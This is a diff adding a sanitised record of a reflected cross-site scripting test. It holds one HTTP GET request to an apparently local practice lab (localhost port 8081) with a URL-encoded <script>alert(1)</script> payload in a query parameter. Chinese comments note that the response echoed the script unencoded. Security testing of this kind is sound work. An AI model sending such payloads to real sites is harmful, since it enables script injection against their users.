@@ -1,0 +1,6 @@
+GET /vulnerabilities/xss_r/?name=%3Cscript%3Ealert%281%29%3C%2Fscript%3E&Submit=Submit HTTP/1.1
+Host: 127.0.0.1:8081
+
+# 脱敏请求示例。
+# Cookie、Referer、User-Agent 等个人环境字段已省略。
+# 响应中返回了未经 HTML 编码的 <script>alert(1)</script>。
